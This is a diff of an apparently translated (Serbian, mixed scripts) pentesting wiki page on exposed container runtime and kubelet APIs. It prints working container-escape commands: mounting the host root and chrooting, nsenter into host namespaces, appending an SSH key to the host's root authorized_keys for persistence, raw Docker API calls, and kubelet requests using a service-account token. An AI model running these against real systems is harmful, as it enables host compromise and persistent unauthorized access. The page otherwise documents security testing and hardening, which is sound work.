@@ -1,22 +1,22 @@
-# Izloženost Runtime API-ja i daemon-a
+# <span class="translation-source-anchor" id="runtime-api-and-daemon-exposure"></span>Изложеност API-ја за извршавање и демона
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Pregled
+## <span class="translation-source-anchor" id="overview"></span>Pregled
 
-Mnogi stvarni kompromitovani kontejneri uopšte ne počinju bekstvom iz namespace-a. Počinju pristupom kontrolnoj ravni runtime-a. Ako workload može da komunicira sa `dockerd`, `containerd`, CRI-O, Podman-om ili kubelet-om preko montiranog Unix socket-a ili izloženog TCP listener-a, napadač može da zatraži novi kontejner sa većim privilegijama, montira host filesystem, pridruži se host namespace-ovima ili preuzme osetljive informacije o node-u. U tim slučajevima, runtime API je stvarna bezbednosna granica, a njegovo kompromitovanje funkcionalno je veoma blisko kompromitovanju host-a.
+Многа стварна компромитовања контејнера уопште не почињу бекством из простора имена. Почињу приступом контролној равни система за извршавање. Ако радно оптерећење може да комуницира са `dockerd`, `containerd`, CRI-O, Podman-ом или kubelet-ом преко прикључене Unix утичнице или изложеног TCP слушаоца, нападач може да затражи нови контејнер са већим привилегијама, прикључи систем датотека хоста, придружи се просторима имена хоста или преузме осетљиве информације о чвору. У тим случајевима, API система за извршавање представља стварну безбедносну границу, а његово компромитовање је практично исто што и компромитовање хоста.
 
-Zato izloženost runtime socket-a treba dokumentovati odvojeno od zaštita kernela. Kontejner sa uobičajenim seccomp-om, capabilities-ima i MAC ograničenjima i dalje može biti na samo jedan API poziv od kompromitovanja host-a ako je `/var/run/docker.sock` ili `/run/containerd/containerd.sock` montiran unutar njega. Kernel izolacija trenutnog kontejnera može da radi tačno kako je predviđeno, dok je upravljačka ravan runtime-a i dalje potpuno izložena.
+Зато изложеност утичнице система за извршавање треба документовано обрадити одвојено од заштита језгра. Контејнер са уобичајеним seccomp ограничењима, могућностима и MAC ограничењима и даље може бити на само један API позив од компромитовања хоста ако је у њему прикључен `/var/run/docker.sock` или `/run/containerd/containerd.sock`. Изолација језгра тренутног контејнера може да функционише тачно како је замишљено, док је раван за управљање системом за извршавање и даље потпуно изложена.
 
-## Modeli pristupa daemon-u
+## <span class="translation-source-anchor" id="daemon-access-models"></span>Модели приступа демону
 
-Docker Engine tradicionalno izlaže svoj privilegovani API preko lokalnog Unix socket-a `unix:///var/run/docker.sock`. Istorijski je bio izložen i udaljeno preko TCP listener-a kao što je `tcp://0.0.0.0:2375` ili TLS-om zaštićenog listener-a na portu `2376`. Udaljeno izlaganje daemon-a bez jake TLS zaštite i autentifikacije klijenta praktično pretvara Docker API u udaljeni root interfejs.
+Docker Engine традиционално излаже свој привилеговани API преко локалне Unix утичнице на адреси `unix:///var/run/docker.sock`. Историјски је био доступан и даљински преко TCP слушалаца, као што је `tcp://0.0.0.0:2375`, или слушаоца заштићеног TLS-ом на порту `2376`. Даљинско излагање демона без снажног TLS-а и провере аутентичности клијента практично претвара Docker API у удаљени интерфејс са root приступом.
 
-containerd, CRI-O, Podman i kubelet izlažu slične površine visokog uticaja. Nazivi i tokovi rada se razlikuju, ali logika je ista. Ako interfejs omogućava pozivaocu da kreira workload-e, montira host putanje, preuzima credentials ili menja pokrenute kontejnere, taj interfejs je privilegovani upravljački kanal i tako ga treba i tretirati.
+containerd, CRI-O, Podman и kubelet излажу сличне површине високог утицаја. Називи и токови рада се разликују, али логика је иста. Ако интерфејс омогућава позиваоцу да креира радна оптерећења, прикључује путање хоста, преузима акредитиве или мења покренуте контејнере, онда је то привилеговани канал за управљање и треба га тако и третирати.
 
-Veb UI za upravljanje kontejnerima može da izloži istu granicu bez direktnog pristupa lokalnog naloga socket-u. Na primer, [Portainer issue #493](https://github.com/portainer/portainer/issues/493) dokumentovao je neautentifikovano resetovanje administratorske lozinke u starijoj verziji 1.11.1. Lokalno dostupan UI tretirajte samo kao smernicu za proveru: potvrdite instaliranu verziju i ponašanje autentifikacije, stvarnu administratorsku kontrolu i da li njegov upravljani endpoint može da kreira kontejnere sa host bind mount-om sa pravom upisa. [Portainer documents](https://docs.portainer.io/admin/environments/add/docker/socket) da upravljanje zasnovano na socket-u zahteva pristup Docker socket-u; rootless ili ograničeni endpoint menja uticaj na host. Nemojte zaključivati da postoji propust u autentifikaciji ili root pristup host-u samo na osnovu naziva procesa, porta ili niza verzije.
+Веб-кориснички интерфејс за управљање контејнерима може да изложи исту границу и без давања директног приступа локалног налога утичници. На пример, [Portainer issue #493](https://github.com/portainer/portainer/issues/493) је документовао незаштићено ресетовање администраторске лозинке у застарелој верзији 1.11.1. Третирајте локално доступан интерфејс само као траг за проверу: утврдите која је верзија инсталирана и како функционише аутентификација, да ли корисник заиста има администраторска овлашћења и да ли управљана крајња тачка може да креира контејнере са уписивим прикључењем директоријума хоста. [Portainer у документацији наводи](https://docs.portainer.io/admin/environments/add/docker/socket) да управљање преко утичнице захтева приступ Docker утичници; крајња тачка без root привилегија или са ограниченим овлашћењима мења утицај на хост. Немојте само на основу назива процеса, порта или низа верзије закључити да постоји пропуст у аутентификацији или приступ root налогу на хосту.
 
-Uobičajene lokalne putanje koje vredi proveriti su:
+Уобичајене локалне путање које вреди проверити су:
 
 ```text
 /var/run/docker.sock
@@ -29,24 +29,38 @@ Uobičajene lokalne putanje koje vredi proveriti su:
 /run/firecracker-containerd.sock
 ```
 
-Stariji ili specijalizovaniji stekovi mogu izlagati i krajnje tačke kao što su `dockershim.sock`, `frakti.sock` ili `rktlet.sock`. One su ređe u modernim okruženjima, ali ako naiđete na njih, treba postupati jednako oprezno, jer predstavljaju površine za kontrolu runtime-a, a ne obične aplikacione sockete.
+Старији или специјализованији стекови могу да излажу и крајње тачке као што су `dockershim.sock`, `frakti.sock` или `rktlet.sock`. Оне су ређе у савременим окружењима, али када наиђете на њих, треба поступати с истим опрезом јер представљају површине за контролу система за извршавање, а не обичне утичнице апликација.
 
-## Secure Remote Access
+### <span class="translation-source-anchor" id="validate-equivalent-docker-api-mount-forms-at-the-management-proxy"></span>Проверите еквивалентне облике прикључивања Docker API-ја на проксију за управљање
 
-Ako daemon mora biti izložen izvan lokalnog socketa, veza treba da bude zaštićena pomoću TLS-a, po mogućnosti uz međusobnu autentifikaciju, tako da daemon proverava klijenta, a klijent proverava daemon. Stara navika da se Docker daemon radi lakšeg korišćenja otvara preko običnog HTTP-a jedna je od najopasnijih grešaka u administraciji kontejnera, jer je površina API-ja dovoljno moćna da direktno kreira privilegovane kontejnere.
+Upravljački interfejs može da dozvoli kreiranje kontejnera, a da pritom zabrani povezivanje direktorijuma sa hosta. I nizovi `HostConfig.Binds` i objekti `HostConfig.Mounts` mogu da zatraže povezivanje direktorijuma sa hosta preko Docker API-ja. Portainer proksi za kreiranje kontejnera proveravao je `Binds`, ali je propuštao stavke `Mounts` sa `Type: "bind"`. Autentifikovani korisnik koji nije administrator, ali ima dozvolu za kreiranje kontejnera, mogao je da iskoristi alternativno polje uprkos ograničenju povezivanja direktorijuma sa hosta.<sup>[[3]](#references)[[4]](#references)</sup> Relevantni fragment tela zahteva je:<sup>[[3]](#references)</sup>
 
-Istorijski Docker obrazac konfiguracije izgledao je ovako:
+```json
+{
+  "HostConfig": {
+    "Mounts": [{"Type": "bind", "Source": "/host/path", "Target": "/mnt/host"}]
+  }
+}
+```
+
+Ako ranjivi proksi prihvati zahtev, demon montira izvor sa sopstvenim privilegijama; montiranje sa pravom upisa i čitanja može da izloži datoteke sa hosta kontejneru. Ovo je propust u autorizaciji proksija, a ne neautentifikovani pristup Docker demonu. Pri proceni ograničenja proksija za povezivanje direktorijuma sa hosta, testirajte oba oblika API-ja.<sup>[[3]](#references)</sup>
+
+## <span class="translation-source-anchor" id="secure-remote-access"></span>Bezbedan udaljeni pristup
+
+Ako demon mora da bude izložen izvan lokalnog priključka, vezu treba zaštititi pomoću TLS-a, po mogućnosti i uz međusobnu autentifikaciju, tako da demon proverava klijenta, a klijent demon. Stara navika da se Docker demon radi praktičnosti izloži preko nešifrovanog HTTP-a jedna je od najopasnijih grešaka u administraciji kontejnera, jer je površina API-ja dovoljno moćna da direktno kreira privilegovane kontejnere.
+
+Istorijski obrazac Docker konfiguracije izgledao je ovako:
 
 ```bash
 DOCKER_OPTS="-H unix:///var/run/docker.sock -H tcp://192.168.56.101:2376"
 sudo service docker restart
 ```
 
-Na hostovima zasnovanim na systemd-u, komunikacija sa daemon-om može da se pojavi i kao `fd://`, što znači da proces nasleđuje unapred otvoreni socket od systemd-a, umesto da ga sam direktno veže. Važna pouka nije tačna sintaksa, već bezbednosna posledica. Čim daemon počne da osluškuje izvan lokalnog socket-a sa strogo ograničenim dozvolama, bezbednost transporta i autentifikacija klijenata postaju obavezne, a ne opcione mere ojačavanja bezbednosti.
+Na hostovima zasnovanim na systemd-u, komunikacija sa demonom može da se obavlja i preko `fd://`, što znači da proces nasleđuje unapred otvoren priključak od systemd-a, umesto da ga sam neposredno otvara. Važna pouka nije tačna sintaksa, već bezbednosne posledice. Čim demon počne da osluškuje van lokalnog priključka sa strogo ograničenim dozvolama, bezbednost prenosa i autentifikacija klijenata postaju obavezne, a ne opciono dodatno ojačavanje bezbednosti.
 
-## Zloupotreba
+## <span class="translation-source-anchor" id="abuse"></span>Злоупотреба
 
-Ako je prisutan runtime socket, utvrdite koji je, da li postoji kompatibilan klijent i da li je moguć pristup putem sirovog HTTP-a ili gRPC-a:
+Ako je prisutan priključak izvršnog okruženja, utvrdite koji je, da li postoji kompatibilan klijent i da li je moguć pristup preko sirovog HTTP-a ili gRPC-a:
 
 ```bash
 find / -maxdepth 3 \( -name docker.sock -o -name containerd.sock -o -name crio.sock -o -name podman.sock -o -name kubelet.sock \) 2>/dev/null
@@ -60,11 +74,11 @@ crictl --runtime-endpoint unix:///var/run/crio/crio.sock ps 2>/dev/null
 buildctl --addr unix:///run/buildkit/buildkitd.sock debug workers 2>/dev/null
 ```
 
-Ove komande su korisne jer razlikuju nepostojeću putanju, montirani ali nedostupan socket i aktivan privilegovani API. Ako klijent uspe, sledeće pitanje je da li API može da pokrene novi kontejner sa host bind mount-om ili deljenjem host namespace-a.
+Ove komande su korisne jer razlikuju nefunkcionalnu putanju, montiran ali nedostupan priključak i aktivni privilegovani API. Ako klijent uspe, sledeće pitanje je da li API može da pokrene novi kontejner sa povezanim direktorijumom sa hosta ili deljenjem imenskog prostora hosta.
 
-### Kada klijent nije instaliran
+### <span class="translation-source-anchor" id="when-no-client-is-installed"></span>Kada klijent nije instaliran
 
-To što nema `docker`, `podman` ili drugog jednostavnog CLI-ja ne znači da je socket bezbedan. Docker Engine koristi HTTP preko svog Unix socket-a, a Podman izlaže i API kompatibilan sa Docker-om i Libpod-native API preko komande `podman system service`. To znači da čak i minimalno okruženje koje ima samo `curl` može biti dovoljno za upravljanje daemon-om:
+Odsustvo programa `docker`, `podman` ili nekog drugog jednostavnog CLI alata ne znači da je priključak bezbedan. Docker Engine koristi HTTP preko Unix priključka, a Podman izlaže i API kompatibilan sa Docker-om i izvorni Libpod API putem komande `podman system service`. To znači da minimalno okruženje koje ima samo `curl` i dalje može biti dovoljno za upravljanje demonom:
 
 ```bash
 curl --unix-socket /var/run/docker.sock http://localhost/_ping
@@ -78,37 +92,37 @@ curl --unix-socket /run/podman/podman.sock http://d/_ping
 curl --unix-socket /run/podman/podman.sock http://d/v1.40.0/images/json
 ```
 
-Za izvršavanje PHP koda ograničeno pomoću `open_basedir`, [Unix socket connections remain a separate route](../../../network-services-pentesting/pentesting-web/php-tricks-esp/php-useful-functions-disable_functions-open_basedir-bypass/#unix-sockets-outside-open_basedir) kada PHP proces ima OS dozvolu za povezivanje.
+Za izvršavanje PHP koda ograničeno direktivom `open_basedir`, [veze preko Unix priključaka predstavljaju zaseban put](../../../network-services-pentesting/pentesting-web/php-tricks-esp/php-useful-functions-disable_functions-open_basedir-bypass/#unix-sockets-outside-open_basedir) ako PHP proces ima dozvolu operativnog sistema da se poveže.
 
-Ovo je važno tokom post-exploitation aktivnosti jer branioci ponekad uklone uobičajene klijentske binarne fajlove, ali ostave montiran management socket. Na Podman hostovima imajte na umu da se putanja visoke vrednosti razlikuje kod rootful i rootless deployment-a: `unix:///run/podman/podman.sock` za rootful servisne instance i `unix://$XDG_RUNTIME_DIR/podman/podman.sock` za rootless instance.
+Ovo je važno tokom posteksploatacije, jer branioci ponekad uklone uobičajene klijentske binarne datoteke, ali ostave montiran upravljački priključak. Na Podman hostovima imajte na umu da se putanja od velike vrednosti razlikuje između rootful i rootless instalacija: `unix:///run/podman/podman.sock` za rootful instance servisa i `unix://$XDG_RUNTIME_DIR/podman/podman.sock` za rootless instance.
 
-### Kompletan primer: Docker socket do root pristupa hostu
+### <span class="translation-source-anchor" id="full-example-docker-socket-to-host-root"></span>Ceo primer: od Docker soketa do root pristupa hostu
 
-Ako je `docker.sock` dostupan, klasičan način za bekstvo je pokretanje novog containera koji montira korenski fajl-sistem hosta, a zatim izvršavanje `chroot` komande nad njim:
+Ako je `docker.sock` dostupan, klasičan način za bekstvo je pokretanje novog kontejnera koji montira korenski sistem datoteka hosta, a zatim izvršavanje komande `chroot` u njega:
 
 ```bash
 docker -H unix:///var/run/docker.sock images
 docker -H unix:///var/run/docker.sock run --rm -it -v /:/host ubuntu:24.04 chroot /host /bin/bash
 ```
 
-Ovo omogućava direktno izvršavanje sa root privilegijama na hostu preko Docker daemon-a. Uticaj nije ograničen samo na čitanje datoteka. Kada uđe u novi container, napadač može da menja datoteke na hostu, prikuplja akreditive, postavi mehanizme za trajni pristup ili pokrene dodatna opterećenja sa privilegijama.
+To omogućava direktno izvršavanje komandi sa root privilegijama na hostu preko Docker demona. Uticaj se ne svodi samo na čitanje datoteka. Kada uđe u novi kontejner, napadač može da menja datoteke na hostu, prikupi akreditive, uspostavi trajno prisustvo ili pokrene dodatna radna opterećenja sa visokim privilegijama.
 
-### Potpun primer: od Docker Socket-a do host namespace-ova
+### <span class="translation-source-anchor" id="full-example-docker-socket-to-host-namespaces"></span>Ceo primer: od Docker soketa do imenskih prostora hosta
 
-Ako napadač umesto pristupa samo datotečnom sistemu preferira ulazak u namespace:
+Ako napadač umesto pristupa samo sistemu datoteka želi da uđe u imenske prostore:
 
 ```bash
 docker -H unix:///var/run/docker.sock run --rm -it --pid=host --privileged ubuntu:24.04 bash
 nsenter --target 1 --mount --uts --ipc --net --pid -- bash
 ```
 
-Ovaj put vodi do hosta tako što se od runtime-a traži da kreira novi kontejner uz eksplicitno izlaganje host namespace-ova, umesto da se iskorišćava postojeći kontejner.
+Ovim putem se dolazi do hosta tako što se od izvršnog okruženja traži da napravi novi kontejner sa eksplicitnim pristupom imenskim prostorima hosta, umesto da se iskorišćava postojeći kontejner.
 
-### Obrazac perzistencije preko Docker socketa
+### <span class="translation-source-anchor" id="docker-socket-persistence-pattern"></span>Obrazac za održavanje pristupa preko Docker soketa
 
-Kontrola runtime-a može da se koristi i za perzistenciju, a ne samo za jednokratni shell. Opšti obrazac je da se kreira pomoćni kontejner sa host mount-om, da se u montirani host fajl-sistem upiše materijal za ovlašćeni pristup ili startup hook, a zatim proveri da li ga host koristi.
+Kontrola izvršnog okruženja može se koristiti i za održavanje pristupa, a ne samo za jednokratnu ljusku. Uobičajeni obrazac je da se napravi pomoćni kontejner sa montiranom putanjom na hostu, da se u montirani sistem datoteka hosta upišu odobreni podaci za pristup ili skripta za pokretanje, a zatim proveri da li ih host koristi.
 
-Primer:
+Primer izgleda ovako:
 
 ```bash
 docker -H unix:///var/run/docker.sock run -d --name helper -v /:/host ubuntu:24.04 sleep infinity
@@ -117,11 +131,11 @@ docker -H unix:///var/run/docker.sock cp ./id_ed25519.pub helper:/tmp/key.pub
 docker -H unix:///var/run/docker.sock exec helper sh -c 'cat /tmp/key.pub >>/host/root/.ssh/authorized_keys'
 ```
 
-Ista ideja može da cilja systemd jedinice, cron fragmente, datoteke za pokretanje aplikacija ili SSH ključeve, u zavisnosti od toga šta operator želi da dokaže. Važno je da se trajna izmena vrši preko runtime daemonovih ovlašćenja nad sistemom datoteka hosta, a ne putem dodatnih privilegija u originalnom kontejneru.
+Ista ideja može se primeniti na systemd jedinice, cron fragmente, datoteke za pokretanje aplikacija ili SSH ključeve, u zavisnosti od toga šta operater želi da dokaže. Važno je to što se trajna izmena vrši preko ovlašćenja demona izvršnog okruženja nad sistemom datoteka hosta, a ne pomoću dodatnih privilegija u originalnom kontejneru.
 
-### Pivot pomoću Raw Docker API pomoćnog alata
+### <span class="translation-source-anchor" id="raw-docker-api-helper-pivot"></span>Preusmeravanje preko pomoćnog kontejnera i sirovog Docker API-ja
 
-Kada Docker CLI nije dostupan, isti tok rada sa pomoćnim alatom i montiranjem hosta može da se pokrene putem HTTP-a preko Unix socketa. Opšti tok je: potvrditi API, napraviti pomoćni kontejner sa host bind mountom, pokrenuti ga, napraviti exec instancu i pokrenuti taj exec.
+Kada Docker CLI nije dostupan, isti postupak sa pomoćnim kontejnerom i montiranjem hosta može se izvesti preko HTTP-a putem Unix soketa. Uobičajeni postupak je: proveriti API, napraviti pomoćni kontejner sa vezanim montiranjem hosta, pokrenuti ga, napraviti exec instancu i pokrenuti je.
 
 ```bash
 curl --unix-socket /var/run/docker.sock http://localhost/_ping
@@ -136,11 +150,11 @@ curl --unix-socket /var/run/docker.sock \
   -X POST http://localhost/v1.54/containers/helper/exec
 ```
 
-Konačan zahtev `/exec/<id>/start` zavisi od vraćenog exec ID-ja, ali bezbednosni aspekt ne zavisi od tačne JSON obrade: direktan pristup API-ju rootful Docker daemon-a dovoljan je da se zatraži pomoćno radno opterećenje sa većim privilegijama.
+Završni `/exec/<id>/start` zahtev zavisi od vraćenog exec ID-ja, ali bezbednosni značaj ne zavisi od tačnog načina sastavljanja JSON-a: pristup sirovom API-ju Docker demona sa root privilegijama dovoljan je da se zatraži pomoćno radno opterećenje sa većim privilegijama.
 
-### Pun primer: containerd socket
+### <span class="translation-source-anchor" id="full-example-containerd-socket"></span>Ceo primer: containerd soket
 
-Montirani `containerd` socket obično je podjednako opasan:<sup>[[1]](#references)</sup>
+Montirani `containerd` soket obično je podjednako opasan:<sup>[[1]](#references)</sup>
 
 ```bash
 ctr --address /run/containerd/containerd.sock images pull docker.io/library/busybox:latest
@@ -148,7 +162,7 @@ ctr --address /run/containerd/containerd.sock run --tty --privileged --mount typ
 chroot /host /bin/sh
 ```
 
-Ako je dostupan klijent sličniji Docker-u, `nerdctl` može biti praktičniji od `ctr` jer podržava poznate zastavice kao što su `--privileged`, `--pid=host` i `-v`:
+Ako je dostupan klijent sličniji Dockeru, `nerdctl` može biti praktičniji od `ctr` jer nudi poznate opcije kao što su `--privileged`, `--pid=host` i `-v`:
 
 ```bash
 nerdctl --address /run/containerd/containerd.sock --namespace k8s.io run --rm -it \
@@ -156,20 +170,20 @@ nerdctl --address /run/containerd/containerd.sock --namespace k8s.io run --rm -i
 chroot /host /bin/sh
 ```
 
-Uticaj je ponovo kompromitacija hosta. Čak i ako nema alata specifičnih za Docker, drugi runtime API i dalje može da pruži iste administrativne mogućnosti. Na Kubernetes čvorovima, `crictl` takođe može biti dovoljan za izviđanje i interakciju sa kontejnerima jer direktno komunicira sa CRI endpoint-om.
+Uticaj je ponovo kompromitovanje hosta. Čak i ako alati specifični za Docker nisu dostupni, drugi API izvršnog okruženja i dalje može da pruži ista administrativna ovlašćenja. Na Kubernetes čvorovima, `crictl` može biti dovoljan i za izviđanje i za interakciju sa kontejnerima jer direktno komunicira sa CRI krajnjom tačkom.
 
-### BuildKit soket
+### <span class="translation-source-anchor" id="buildkit-socket"></span>BuildKit soket
 
-`buildkitd` je lako prevideti jer se često smatra „samo pozadinskim procesom za build“, ali taj daemon je i dalje privilegovana kontrolna ravan. Dostupan `buildkitd.sock` može napadaču omogućiti da pokrene proizvoljne build korake, pregleda mogućnosti worker-a, koristi lokalne kontekste iz kompromitovanog okruženja i zatraži opasna prava, kao što su `network.host` ili `security.insecure`, ako je daemon konfigurisan da ih dozvoli.
+Lako je prevideti `buildkitd` jer ga ljudi često smatraju „samo pozadinskim sistemom za izgradnju“, ali taj demon je i dalje privilegovana kontrolna ravan. Dostupan `buildkitd.sock` može napadaču omogućiti da pokreće proizvoljne korake izgradnje, pregleda mogućnosti radnika i koristi lokalne kontekste iz kompromitovanog okruženja, kao i da zatraži opasna ovlašćenja, poput `network.host` ili `security.insecure`, ako je demon podešen da ih dozvoli.
 
-Prvi korisni koraci su:
+Korisne početne provere su:
 
 ```bash
 buildctl --addr unix:///run/buildkit/buildkitd.sock debug workers
 buildctl --addr unix:///run/buildkit/buildkitd.sock du
 ```
 
-Ako daemon prihvata zahteve za build, proverite da li su dostupna nesigurna ovlašćenja:
+Ako demon prihvata zahteve za izgradnju, proverite da li su dostupna nesigurna ovlašćenja:
 
 ```bash
 buildctl --addr unix:///run/buildkit/buildkitd.sock build \
@@ -181,11 +195,11 @@ buildctl --addr unix:///run/buildkit/buildkitd.sock build \
   --output type=local,dest=/tmp/buildkit-out
 ```
 
-Tačan uticaj zavisi od konfiguracije daemona, ali rootful BuildKit servis sa permisivnim entitlements nije bezazlena pogodnost za developere. Tretirajte ga kao još jednu administrativnu površinu visoke vrednosti, naročito na CI runnerima i deljenim build čvorovima.
+Tačan uticaj zavisi od konfiguracije demona, ali BuildKit servis sa root privilegijama i permisivnim ovlašćenjima nije bezazlen alat za programere. Tretirajte ga kao još jednu administrativnu površinu visokog značaja, naročito na CI izvršiocima i deljenim čvorovima za izgradnju.
 
-### Kubelet API preko TCP-a
+### <span class="translation-source-anchor" id="kubelet-api-over-tcp"></span>Kubelet API preko TCP-a
 
-Kubelet nije container runtime, ali je i dalje deo ravni za upravljanje čvorom i često se razmatra u okviru iste granice poverenja. Ako je bezbedni port kubeleta `10250` dostupan iz workload-a ili su izloženi akreditivi čvora, kubeconfig fajlovi ili proxy prava, napadač može da izlista Pod-ove, preuzme logove ili izvršava komande u kontejnerima lokalnim za čvor, a da pritom uopšte ne prolazi kroz admission putanju Kubernetes API servera.
+Kubelet nije izvršno okruženje za kontejnere, ali je i dalje deo upravljačkog sloja čvora i često se razmatra u okviru iste granice poverenja. Ako je bezbedni port kubeleta `10250` dostupan iz radnog opterećenja ili su izloženi akreditivi čvora, kubeconfig datoteke ili prava proksija, napadač može da izlista podove, preuzme evidencije, ili izvršava komande u kontejnerima na samom čvoru, a da pritom uopšte ne prolazi kroz prijemnu putanju Kubernetes API servera.
 
 Počnite jednostavnim otkrivanjem:
 
@@ -196,11 +210,11 @@ TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token 2>/dev/null)
 curl -sk -H "Authorization: Bearer $TOKEN" https://127.0.0.1:10250/pods
 ```
 
-Ako putanja kubelet-a ili API-server proxy-ja autorizuje `exec`, klijent koji podržava WebSocket može to da iskoristi za izvršavanje koda u drugim kontejnerima na čvoru. Zato je i `nodes/proxy` sa samo dozvolom `get` opasniji nego što zvuči: zahtev i dalje može da dođe do kubelet endpoint-a koji izvršavaju komande, a te direktne interakcije sa kubelet-om ne pojavljuju se u uobičajenim Kubernetes audit logovima.<sup>[[2]](#references)</sup>
+Ako kubelet ili putanja proksija API servera odobrava `exec`, klijent koji podržava WebSocket može to da iskoristi za izvršavanje koda u drugim kontejnerima na čvoru. Zato je i `nodes/proxy` sa dozvolom samo za `get` opasniji nego što deluje: zahtev i dalje može da dođe do kubelet krajnjih tačaka koje izvršavaju komande, a te direktne interakcije sa kubeletom ne pojavljuju se u uobičajenim Kubernetes evidencijama nadzora.<sup>[[2]](#references)</sup>
 
-## Provere
+## <span class="translation-source-anchor" id="checks"></span>Provere
 
-Cilj ovih provera je da utvrde da li kontejner može da dođe do neke upravljačke ravni koja je trebalo da ostane izvan granice poverenja.
+Cilj ovih provera je da se utvrdi da li kontejner može da pristupi nekom upravljačkom sloju koji je trebalo da ostane izvan granice poverenja.
 
 ```bash
 mount | grep -E '/var/run|/run|docker.sock|containerd.sock|crio.sock|podman.sock|kubelet.sock'
@@ -211,24 +225,25 @@ find /run /var/run -maxdepth 3 \( -name 'buildkitd.sock' -o -name 'podman.sock' 
 
 Šta je ovde zanimljivo:
 
-- Montirani runtime socket obično je direktan administratorski mehanizam, a ne puko otkrivanje informacija.
-- TCP listener na portu `2375` bez TLS-a treba tretirati kao stanje koje omogućava daljinsko preuzimanje sistema.
-- Promenljive okruženja kao što je `DOCKER_HOST` često otkrivaju da je workload namerno osmišljen da komunicira sa runtime okruženjem hosta.
+- Priključena utičnica izvršnog okruženja obično predstavlja direktnu mogućnost administrativnog upravljanja, a ne puko otkrivanje informacija.
+- TCP port koji osluškuje na `2375` bez TLS-a treba smatrati uslovom za daljinsko kompromitovanje.
+- Promenljive okruženja kao što je `DOCKER_HOST` često otkrivaju da je radno opterećenje namerno osmišljeno da komunicira sa izvršnim okruženjem na hostu.
 
-## Podrazumevane postavke runtime okruženja
+## <span class="translation-source-anchor" id="runtime-defaults"></span>Podrazumevane postavke okruženja izvršavanja
 
-| Runtime / platforma | Podrazumevano stanje | Podrazumevano ponašanje | Uobičajeno ručno slabljenje bezbednosti |
+| Okruženje izvršavanja / platforma | Podrazumevano stanje | Подразумевано понашање | Често ручно ублажавање |
 | --- | --- | --- | --- |
-| Docker Engine | Podrazumevano lokalni Unix socket | `dockerd` sluša na lokalnom socketu, a daemon se obično pokreće sa root privilegijama | montiranje `/var/run/docker.sock`, izlaganje `tcp://...:2375`, slab ili nedostajući TLS na `2376` |
-| Podman | Podrazumevano CLI bez daemon-a | Za uobičajenu lokalnu upotrebu nije potreban dugotrajni privilegovani daemon; API socketi ipak mogu biti izloženi kada je omogućena komanda `podman system service` | izlaganje `podman.sock`, široka dostupnost servisa, rootful API upotreba |
-| containerd | Lokalni privilegovani socket | Administrativni API je izložen preko lokalnog socketa i obično ga koriste alati višeg nivoa | montiranje `containerd.sock`, širok pristup komandama `ctr` ili `nerdctl`, izlaganje privilegovanih namespace-ova |
-| CRI-O | Lokalni privilegovani socket | CRI endpoint je namenjen pouzdanim komponentama na samom node-u | montiranje `crio.sock`, izlaganje CRI endpoint-a nepouzdanim workload-ovima |
-| Kubernetes kubelet | API za upravljanje dostupan samo na node-u | Kubelet ne bi trebalo da bude široko dostupan iz Pod-ova; pristup može otkriti stanje pod-ova, akreditive i mogućnosti izvršavanja, u zavisnosti od authn/authz podešavanja | montiranje kubelet socket-a ili sertifikata, slaba kubelet autentifikacija, host networking uz dostupan kubelet endpoint |
+| Docker Engine | Podrazumevano koristi lokalnu Unix utičnicu | `dockerd` osluškuje na lokalnoj utičnici, a demon je obično pokrenut sa root privilegijama | priključivanje `/var/run/docker.sock`, izlaganje `tcp://...:2375`, slab ili nedostajući TLS na `2376` |
+| Podman | Podrazumevano CLI bez demona | Za uobičajenu lokalnu upotrebu nije potreban dugotrajni privilegovani demon; API soketi ipak mogu biti izloženi kada je omogućena opcija `podman system service` | izlaganje `podman.sock`, široka dostupnost servisa, rootful upotreba API-ja |
+| containerd | Lokalni privilegovani soket | Administrativni API izložen preko lokalnog soketa, koji obično koriste alati višeg nivoa | montiranje `containerd.sock`, širok pristup pomoću `ctr` ili `nerdctl`, izlaganje privilegovanih prostora imena |
+| CRI-O | Lokalni privilegovani soket | CRI krajnja tačka namenjena je pouzdanim komponentama na samom čvoru | montiranje `crio.sock`, izlaganje CRI krajnje tačke nepouzdanim radnim opterećenjima |
+| Kubernetes kubelet | Upravljački API na samom čvoru | Kubelet ne bi trebalo da bude široko dostupan iz Podova; pristup može otkriti stanje podova, akreditive i mogućnosti izvršavanja, u zavisnosti od autentifikacije i autorizacije | montiranje kubelet soketa ili sertifikata, slaba autentifikacija kubeleta, umrežavanje hosta uz dostupan kubelet krajnji endpoint |
 
 
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Eksploatacija containerd socket-a, prvi deo](https://thegreycorner.com/2025/02/12/containerd-socket-exploitation-part-1.html)
+- [1] [Eksploatacija containerd soketa, 1. deo](https://thegreycorner.com/2025/02/12/containerd-socket-exploitation-part-1.html)
 - [2] [Rizici zaobilaženja Kubernetes API servera](https://kubernetes.io/docs/concepts/security/api-server-bypass-risks/)
-{{#include ../../../banners/hacktricks-training.md}}
+- [3] [Bezbednosno obaveštenje Portainer-a — zaobilaženje ograničenja bind-mount-a pomoću HostConfig.Mounts](https://github.com/portainer/portainer/security/advisories/GHSA-7fw3-x4r2-g7wc)
+- [4] [Securelist — bezbednost virtuelizacije: slučajevi ransomware napada na ESXi i Proxmox](https://securelist.com/virtualization-security-esxi-and-proxmox-ransomware-cases/121819)
